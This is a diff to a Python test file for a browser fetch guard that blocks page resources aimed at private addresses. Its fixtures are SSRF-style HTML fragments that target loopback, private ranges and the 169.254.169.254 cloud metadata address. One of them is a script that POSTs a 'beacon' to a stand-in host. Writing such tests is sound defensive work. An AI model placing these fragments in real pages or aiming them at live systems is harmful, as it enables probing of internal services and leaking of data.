@@ -52,19 +52,25 @@ class ActualBrowserGuardTests(unittest.IsolatedAsyncioTestCase):
                 return error, targets
         return result, targets
 
-    async def test_private_iframe_script_image_and_javascript_redirect_are_guarded(self):
+    async def test_private_iframe_script_and_image_are_dropped_and_page_kept(self):
         fixtures = (
             '<iframe src="http://127.0.0.1/private"></iframe>',
             '<script src="http://169.254.169.254/private"></script>',
             '<img src="http://10.1.2.3/private">',
-            '<script>location.href="http://127.0.0.1/private";</script>',
+            '<script>fetch("http://192.0.2.1/beacon", {method: "POST", body: "x"});</script>',
         )
         for fragment in fixtures:
             with self.subTest(fragment=fragment):
                 result, targets = await self.fixture_fetch("<html><body><p>Trusted fixture</p>" + fragment + "</body></html>")
-                self.assertIsInstance(result, Failure)
-                self.assertEqual(result.code, "rejected")
-                self.assertTrue(targets)
+                self.assertIsInstance(result, dict, str(result))
+                self.assertIn("Trusted fixture", result["html"])
+                self.assertEqual(targets, [ROOT])
+
+    async def test_javascript_redirect_of_the_page_to_private_address_fails_the_page(self):
+        result, targets = await self.fixture_fetch('<html><body><p>Trusted fixture</p><script>location.href="http://127.0.0.1/private";</script></body></html>')
+        self.assertIsInstance(result, Failure)
+        self.assertEqual(result.code, "rejected")
+        self.assertEqual(targets, [ROOT])
 
     async def test_http_redirect_destination_is_guarded(self):
         result, targets = await self.fixture_fetch("", redirect="http://127.0.0.1/private")
